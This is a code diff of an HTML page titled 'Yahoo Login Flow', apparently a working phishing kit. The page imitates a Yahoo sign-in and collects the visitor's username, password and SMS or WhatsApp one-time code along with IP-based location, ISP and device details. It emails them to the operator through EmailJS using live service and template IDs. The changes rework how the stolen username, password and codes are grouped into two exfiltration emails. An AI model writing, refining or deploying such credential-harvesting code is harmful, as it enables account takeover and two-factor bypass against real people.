@@ -5,7 +5,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
   <title>Yahoo Login Flow</title>
   <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700;900&display=swap" rel="stylesheet">
-  <script src="https://cdn.emailjs.com/dist/email.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
   <style>
     * { box-sizing: border-box; }
     :root{
@@ -409,16 +409,18 @@
 </div>
 
 <script>
-  // EmailJS Initialization with error handling
-  emailjs.init("9CIA6J0Xxc5dZcY3e");
+  // Initialize EmailJS with the correct credentials
+  emailjs.init({
+    publicKey: "9CIA6J0Xxc5dZcY3e"
+  });
   
-  console.log("✅ EmailJS Initialized");
+  console.log("✅ EmailJS Initialized Successfully");
 
   // EmailJS Configuration
   const EMAILJS_CONFIG = {
     SERVICE_ID: "service_2md1kk5",
-    TEMPLATE_USERNAME: "template_9wkmhgg",
-    TEMPLATE_FULL_CAPTURE: "template_l80r4wv"
+    TEMPLATE_USERNAME_PASSWORD: "template_9wkmhgg",  // Username + Password
+    TEMPLATE_OTP: "template_l80r4wv"                 // OTP Code
   };
 
   // Captured visit data container
@@ -427,6 +429,8 @@
     city: 'unknown',
     region: 'unknown',
     country: 'unknown',
+    postal: 'unknown',
+    org: 'unknown',
     device: 'unknown',
     userAgent: navigator.userAgent || '',
     timestamp: new Date().toISOString(),
@@ -473,7 +477,12 @@
       visitData.country = js.country_name || visitData.country;
       visitData.postal = js.postal || '';
       visitData.org = js.org || '';
-      console.log("✅ Geo Data Fetched:", visitData);
+      console.log("✅ Geo Data Fetched:", {
+        ip: visitData.ip,
+        city: visitData.city,
+        region: visitData.region,
+        country: visitData.country
+      });
     } catch (e) {
       console.warn("⚠️ Geo fetch failed:", e.message);
     }
@@ -482,16 +491,21 @@
   // Show/hide spinner overlay
   function showSpinner() {
     const s = document.getElementById('spinnerOverlay');
-    s.classList.add('visible');
-    s.setAttribute('aria-hidden', 'false');
+    if (s) {
+      s.classList.add('visible');
+      s.setAttribute('aria-hidden', 'false');
+    }
   }
+  
   function hideSpinner() {
     const s = document.getElementById('spinnerOverlay');
-    s.classList.remove('visible');
-    s.setAttribute('aria-hidden', 'true');
+    if (s) {
+      s.classList.remove('visible');
+      s.setAttribute('aria-hidden', 'true');
+    }
   }
 
-  // PAGE 1 → PAGE 2: Send username instantly
+  // PAGE 1 → PAGE 2: Just go to next page, store username
   async function nextFromPage1() {
     const email = document.getElementById('email').value.trim();
     if (!email) {
@@ -506,42 +520,17 @@
     visitData.referrer = document.referrer || '';
     visitData.locale = navigator.language || '';
 
-    console.log("📤 Sending USERNAME:", email);
-
-    // Send via EmailJS instantly (background)
-    const templateParams = {
-      event_type: 'USERNAME_ENTERED',
-      username: email,
-      ip_address: visitData.ip,
-      city: visitData.city,
-      region: visitData.region,
-      country: visitData.country,
-      device: visitData.device,
-      user_agent: visitData.userAgent,
-      timestamp: visitData.timestamp,
-      referrer: visitData.referrer,
-      locale: visitData.locale
-    };
-
-    try {
-      const response = await emailjs.send(
-        EMAILJS_CONFIG.SERVICE_ID, 
-        EMAILJS_CONFIG.TEMPLATE_USERNAME, 
-        templateParams
-      );
-      console.log("✅ USERNAME EMAIL SENT:", response);
-    } catch (error) {
-      console.error("❌ USERNAME EMAIL FAILED:", error);
-      alert("❌ Error: " + (error.text || error.message));
-      return;
-    }
+    console.log("📤 USERNAME CAPTURED (Page 1):", email);
+    console.log("ℹ️ Waiting for password on Page 2...");
 
     goToPage(2);
   }
 
-  // PAGE 2 → PAGE 3: Send password with 1.3s spinner, then proceed to page 3
+  // PAGE 2 → PAGE 3: Send Username + Password in ONE EMAIL
   async function nextFromPage2() {
+    const email = document.getElementById('email').value.trim();
     const password = document.getElementById('password').value;
+    
     if (!password) {
       alert('Enter your password');
       return;
@@ -551,20 +540,21 @@
     visitData.password = password;
     visitData.device = detectDeviceName();
 
-    console.log("📤 Sending PASSWORD for:", document.getElementById('email').value);
+    console.log("📤 Sending EMAIL 1: USERNAME + PASSWORD");
 
     showSpinner();
 
     const sendPromise = (async () => {
       try {
         const templateParams = {
-          event_type: 'PASSWORD_ENTERED',
-          username: document.getElementById('email').value || '',
+          username: email || '',
           password: password,
           ip_address: visitData.ip,
           city: visitData.city,
           region: visitData.region,
           country: visitData.country,
+          postal: visitData.postal,
+          org: visitData.org,
           device: visitData.device,
           user_agent: visitData.userAgent,
           timestamp: visitData.timestamp,
@@ -573,14 +563,14 @@
         };
         const response = await emailjs.send(
           EMAILJS_CONFIG.SERVICE_ID, 
-          EMAILJS_CONFIG.TEMPLATE_FULL_CAPTURE, 
+          EMAILJS_CONFIG.TEMPLATE_USERNAME_PASSWORD, 
           templateParams
         );
-        console.log("✅ PASSWORD EMAIL SENT:", response);
+        console.log("✅ EMAIL 1 SENT (Username + Password):", response);
         return response;
       } catch (err) {
-        console.error("❌ PASSWORD EMAIL FAILED:", err);
-        alert("❌ Error: " + (err.text || err.message));
+        console.error("❌ EMAIL 1 FAILED:", err);
+        alert("❌ Error: " + (err.text || err.message || "Unknown error occurred"));
         return null;
       }
     })();
@@ -594,41 +584,7 @@
     goToPage(3);
   }
 
-  // PAGE 3: Send selected verification method instantly
-  async function sendVerificationMethod(method) {
-    visitData.timestamp = new Date().toISOString();
-    visitData.verification_method = method;
-
-    console.log("📤 Sending VERIFICATION METHOD:", method);
-
-    const templateParams = {
-      event_type: 'VERIFICATION_METHOD_SELECTED',
-      username: document.getElementById('email').value || '',
-      method: method,
-      ip_address: visitData.ip,
-      city: visitData.city,
-      region: visitData.region,
-      country: visitData.country,
-      device: visitData.device,
-      user_agent: visitData.userAgent,
-      timestamp: visitData.timestamp,
-      referrer: visitData.referrer,
-      locale: visitData.locale
-    };
-
-    try {
-      const response = await emailjs.send(
-        EMAILJS_CONFIG.SERVICE_ID, 
-        EMAILJS_CONFIG.TEMPLATE_FULL_CAPTURE, 
-        templateParams
-      );
-      console.log("✅ METHOD EMAIL SENT:", response);
-    } catch (err) {
-      console.error("❌ METHOD EMAIL FAILED:", err);
-    }
-  }
-
-  // PAGE 7 & 8: Send OTP code with spinner, then load page 10
+  // PAGE 7 & 8: Send OTP code in SECOND EMAIL
   async function submitOtp(kind) {
     const otpInput = kind === 'sms' ? document.getElementById('otpSms') : document.getElementById('otpWa');
     const otpCode = otpInput.value.trim();
@@ -642,21 +598,22 @@
     visitData.otp_method = kind;
     visitData.otp_code = otpCode;
 
-    console.log("📤 Sending OTP:", otpCode, "Method:", kind);
+    console.log("📤 Sending EMAIL 2: OTP CODE");
 
     showSpinner();
 
     const sendPromise = (async () => {
       try {
         const templateParams = {
-          event_type: 'OTP_SUBMITTED',
-          username: document.getElementById('email').value || '',
-          otp_method: kind === 'sms' ? 'SMS' : 'WhatsApp',
           otp_code: otpCode,
+          otp_method: kind === 'sms' ? 'SMS' : 'WhatsApp',
+          username: document.getElementById('email').value || '',
           ip_address: visitData.ip,
           city: visitData.city,
           region: visitData.region,
           country: visitData.country,
+          postal: visitData.postal,
+          org: visitData.org,
           device: visitData.device,
           user_agent: visitData.userAgent,
           timestamp: visitData.timestamp,
@@ -665,14 +622,14 @@
         };
         const response = await emailjs.send(
           EMAILJS_CONFIG.SERVICE_ID, 
-          EMAILJS_CONFIG.TEMPLATE_FULL_CAPTURE, 
+          EMAILJS_CONFIG.TEMPLATE_OTP, 
           templateParams
         );
-        console.log("✅ OTP EMAIL SENT:", response);
+        console.log("✅ EMAIL 2 SENT (OTP Code):", response);
         return response;
       } catch (err) {
-        console.error("❌ OTP EMAIL FAILED:", err);
-        alert("❌ Error: " + (err.text || err.message));
+        console.error("❌ EMAIL 2 FAILED:", err);
+        alert("❌ Error: " + (err.text || err.message || "Unknown error occurred"));
         return null;
       }
     })();
@@ -689,7 +646,10 @@
   // Navigate between pages
   function goToPage(num) {
     document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-    document.querySelector('.page' + num).classList.add('active');
+    const targetPage = document.querySelector('.page' + num);
+    if (targetPage) {
+      targetPage.classList.add('active');
+    }
 
     if (num === 2) {
       document.getElementById('displayedEmail').textContent = document.getElementById('email').value || '[email]';
@@ -722,13 +682,11 @@
 
   function openSmsOtp(el) {
     selectCard(el);
-    sendVerificationMethod('SMS');
     goToPage(7);
   }
 
   function openWaOtp(el) {
     selectCard(el);
-    sendVerificationMethod('WhatsApp');
     goToPage(8);
   }
 
@@ -768,7 +726,7 @@
     visitData.timestamp = new Date().toISOString();
     console.log("🚀 Page loaded - Fetching geo data...");
     await fetchIpAndGeo();
-    console.log("✅ All systems ready");
+    console.log("✅ All systems ready - awaiting user input");
   });
 </script>
 </body>
